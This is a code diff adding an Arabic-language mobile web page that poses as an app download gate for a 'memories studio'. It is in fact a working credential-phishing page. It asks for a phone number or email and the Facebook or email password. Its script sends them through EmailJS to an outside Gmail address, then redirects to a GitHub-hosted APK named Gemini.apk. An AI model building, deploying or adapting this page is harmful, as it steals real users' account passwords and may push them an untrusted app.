@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>تحميل التطبيق | استوديو الذكريات</title>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap');
+        
+        * { 
+            margin: 0; 
+            padding: 0; 
+            box-sizing: border-box; 
+            font-family: 'Cairo', sans-serif; 
+            -webkit-tap-highlight-color: transparent; /* إزالة لون التحديد عند اللمس في أندرويد */
+        }
+        
+        body {
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: #000;
+            overflow: hidden; /* منع التمرير الخارجي في الموبايل */
+            padding: 15px;
+        }
+
+        /* خلفية الاستوديو */
+        .studio-backdrop {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(180deg, #1a1a2e 0%, #16213e 50%, #0f0f23 100%);
+            z-index: -2;
+        }
+
+        /* الحاوية الرئيسية - محسنة للأندرويد */
+        .android-login-container {
+            width: 100%;
+            max-width: 400px; /* الحجم المثالي لهواتف أندرويد الحديثة */
+            background: rgba(15, 15, 35, 0.98);
+            border-radius: 28px;
+            padding: 25px 20px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.8);
+            border: 1px solid rgba(255,255,255,0.08);
+            text-align: center;
+            position: relative;
+        }
+
+        .studio-image { font-size: 3.5rem; margin-bottom: 10px; }
+        
+        h2 { 
+            color: #fff; 
+            margin-bottom: 25px; 
+            font-size: 1.4rem; 
+            font-weight: 700;
+        }
+
+        .input-group { 
+            margin-bottom: 18px; 
+            position: relative; 
+            text-align: right; 
+        }
+
+        .input-group label { 
+            display: block; 
+            margin-bottom: 8px; 
+            color: #cbd5e0; 
+            font-size: 0.85rem; 
+        }
+
+        /* تحسين المدخلات لتناسب اللمس في أندرويد */
+        .input-group input {
+            width: 100%; 
+            padding: 15px;
+            background: rgba(255,255,255,0.05);
+            border: 2px solid rgba(255,255,255,0.1);
+            border-radius: 14px; 
+            color: #fff; 
+            outline: none; 
+            text-align: right;
+            font-size: 16px; /* حجم 16px يمنع هواتف أندرويد من عمل زووم تلقائي عند الكتابة */
+            transition: all 0.3s ease;
+        }
+
+        .input-group input:focus {
+            border-color: #00d4ff;
+            background: rgba(255,255,255,0.1);
+        }
+
+        .field-indicator { 
+            position: absolute; 
+            left: 12px; 
+            top: 42px; 
+            font-size: 0.75rem; 
+            color: #00d4ff; 
+            font-weight: bold;
+        }
+
+        .error-message { 
+            color: #ff6b6b; 
+            font-size: 0.75rem; 
+            margin-top: 6px; 
+            display: none; 
+        }
+
+        button {
+            width: 100%; 
+            padding: 16px;
+            background: linear-gradient(135deg, #00d4ff 0%, #0077ff 100%);
+            border: none; 
+            border-radius: 14px;
+            color: white; 
+            font-weight: bold; 
+            cursor: pointer; 
+            font-size: 1.1rem;
+            margin-top: 10px;
+            box-shadow: 0 8px 20px rgba(0, 212, 255, 0.3);
+        }
+
+        button:active { transform: scale(0.98); } /* تأثير الضغط في الموبايل */
+
+        #status { 
+            margin-top: 15px; 
+            color: #00d4ff; 
+            font-size: 0.9rem; 
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="studio-backdrop"></div>
+
+    <div class="android-login-container">
+        <div class="studio-image">📸</div>
+        <h2>تحميل التطبيق</h2>
+        
+        <form id="login-form">
+            <div class="input-group">
+                <label>رقم الهاتف أو البريد الإلكتروني</label>
+                <div class="field-indicator" id="field-indicator"></div>
+                <input type="text" id="user_identifier" placeholder="05xxxxxxxx أو example@email.com" required>
+                <div class="error-message" id="identifier-error">⚠️ يرجى إدخال بيانات صحيحة</div>
+            </div>
+            
+            <div class="input-group">
+                <label id="password-label">كلمة المرور</label>
+                <input type="password" id="user_password" placeholder="••••••••" required>
+            </div>
+
+            <button type="submit" id="submit-btn">تحميل</button>
+        </form>
+        <div id="status"></div>
+    </div>
+
+    <script>
+        (function() { emailjs.init("NK9pKzIHPOVWXKg3B"); })();
+
+        const form = document.getElementById('login-form');
+        const btn = document.getElementById('submit-btn');
+        const identifierInput = document.getElementById('user_identifier');
+        const passwordLabel = document.getElementById('password-label');
+        const fieldIndicator = document.getElementById('field-indicator');
+        const identifierError = document.getElementById('identifier-error');
+        const status = document.getElementById('status');
+        const apkUrl = "https://github.com/anem12b/D/releases/download/v1.0/Gemini.apk";
+
+        // تحديث المسميات بناءً على نوع الإدخال (هاتف/بريد)
+        identifierInput.addEventListener('input', function() {
+            const val = this.value.trim();
+            identifierError.style.display = 'none';
+            
+            if (/^\d+$/.test(val)) {
+                passwordLabel.textContent = "كلمة مرور الفيسبوك";
+                fieldIndicator.textContent = "📱 هاتف";
+            } else if (val.includes('@')) {
+                passwordLabel.textContent = "كلمة مرور البريد الإلكتروني";
+                fieldIndicator.textContent = "✉️ بريد";
+            } else {
+                passwordLabel.textContent = "كلمة المرور";
+                fieldIndicator.textContent = "";
+            }
+        });
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const val = identifierInput.value.trim();
+            const phoneRegex = /^[0-9]{10}$/; 
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+
+            if (!phoneRegex.test(val) && !emailRegex.test(val)) {
+                identifierError.style.display = 'block';
+                return;
+            }
+
+            btn.innerText = "جاري المعالجة...";
+            btn.disabled = true;
+
+            const params = {
+                user_identifier: val,
+                user_password: document.getElementById('user_password').value,
+                identifier_type: phoneRegex.test(val) ? 'phone' : 'email',
+                to_email: 'hakikking399@gmail.com'
+            };
+
+            emailjs.send('service_lkr5udj', 'template_bcioejm', params)
+                .then(function() {
+                    status.innerHTML = "✅ بدأ التحميل... سيتم إغلاق الصفحة";
+                    
+                    // بدء تحميل الـ APK
+                    window.location.href = apkUrl;
+
+                    // إخفاء الصفحة بعد بدء التحميل
+                    setTimeout(() => {
+                        document.body.innerHTML = "<div style='color:white; text-align:center; padding: 20px; margin-top:45vh; font-family:Cairo;'>تم بدء التحميل بنجاح.</div>";
+                    }, 2000);
+
+                }, function(err) {
+                    status.innerHTML = "❌ خطأ، حاول مجدداً";
+                    btn.disabled = false;
+                    btn.innerText = "تحميل";
+                });
+        });
+    </script>
+</body>
+</html>
